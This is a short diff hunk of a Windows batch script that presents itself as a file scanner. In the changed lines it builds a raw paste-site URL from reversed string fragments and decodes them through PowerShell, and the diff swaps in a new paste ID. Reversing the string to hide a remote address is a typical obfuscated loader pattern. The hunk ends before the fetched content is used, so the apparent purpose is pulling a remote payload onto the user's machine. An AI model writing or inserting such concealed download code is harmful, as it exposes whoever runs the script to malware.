@@ -16,7 +16,7 @@ set "SCANFILES[9]=C:\Users\%USERNAME%\AppData\Local\Microsoft\Windows\INetCache\
 set "SCANFILES[10]=C:\Windows\System32\drivers\tcpip.sys"
 set "SCANFILES[11]=C:\Users\%USERNAME%\Documents\invoice_2026.pdf.exe"
 
-set "R1=/war/RG5NG/gro.et"
+set "R1=/war/wyEnx/gro.et"
 set "R2=sapd//:sptth"
 powershell -NoProfile -Command ^
   "$r='%R1%%R2%';$u=-join($r[($r.Length-1)..0]);" ^
